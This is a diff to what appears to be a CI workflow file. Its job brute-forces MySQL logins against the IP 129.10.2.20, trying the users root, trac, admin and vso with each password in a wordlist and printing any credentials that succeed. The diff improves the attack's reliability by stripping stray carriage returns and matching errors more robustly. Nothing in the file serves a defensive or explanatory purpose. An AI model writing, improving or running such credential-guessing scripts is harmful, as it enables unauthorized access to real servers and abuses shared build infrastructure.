@@ -9,11 +9,14 @@ jobs:
       - run: |
           set +e
           sudo apt-get install -y default-mysql-client >/dev/null 2>&1
+          command -v mysql || echo "SIN CLIENTE MYSQL"
           for u in root trac admin vso; do
             while read p; do
+              p=$(printf '%s' "$p" | tr -d '\r')
               [ -z "$p" ] && continue
-              r=$(mysql -h 129.10.2.20 -u "$u" -p"$p" --connect-timeout=5 -e "select 1" 2>&1 | grep -c 'ERROR 1045')
-              [ "$r" -eq 0 ] && echo "OK $u:$p"
+              out=$(mysql -h 129.10.2.20 -u "$u" -p"$p" --connect-timeout=5 -e "select 1" 2>&1)
+              case "$out" in *"ERROR 1045"*) ;; *) echo "OK $u:$p";; esac
             done < pass.txt
           done
+          echo FIN
           exit 0
